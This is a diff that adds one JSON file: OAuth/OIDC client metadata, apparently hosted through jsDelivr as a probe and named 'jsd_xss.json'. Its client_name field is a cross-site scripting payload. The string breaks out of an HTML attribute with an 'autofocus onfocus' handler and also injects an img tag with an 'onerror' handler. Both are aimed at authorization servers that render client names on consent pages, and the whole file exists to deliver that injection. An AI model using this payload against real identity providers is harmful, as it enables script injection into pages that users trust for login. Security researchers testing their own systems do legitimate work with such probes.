@@ -1,0 +1,1 @@
+{"client_id": "https://cdn.jsdelivr.net/gh/hxuu/gh-oidc-probe-8a3bde91cc@main/jsd_xss.json", "client_name": "\" autofocus onfocus=alert(1) x=\"<img src=x onerror=alert(2)>", "redirect_uris": ["https://example.com/callback"], "grant_types": ["authorization_code"], "response_types": ["code"], "token_endpoint_auth_method": "none"}
